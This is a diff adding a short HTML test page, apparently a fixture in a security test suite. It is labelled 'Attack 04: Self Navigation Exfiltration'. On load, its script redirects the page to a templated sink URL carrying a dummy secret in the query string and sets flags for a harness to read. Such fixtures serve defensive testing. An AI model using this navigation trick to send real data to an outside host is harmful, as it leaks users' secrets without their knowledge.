@@ -1,0 +1,19 @@
+<!doctype html>
+<html lang="en">
+  <head>
+    <meta charset="UTF-8" />
+    <title>Attack 04: Self Navigation Exfiltration</title>
+  </head>
+  <body>
+    <script>
+      (function () {
+        var target = "{{SINK_HTTP}}/self-nav-exfil?secret=leak";
+        window.__attackResult = { name: "04-self-navigate", target: target };
+        document.documentElement.dataset.attackDone = "1";
+        try {
+          window.location.href = target;
+        } catch (_) {}
+      })();
+    </script>
+  </body>
+</html>
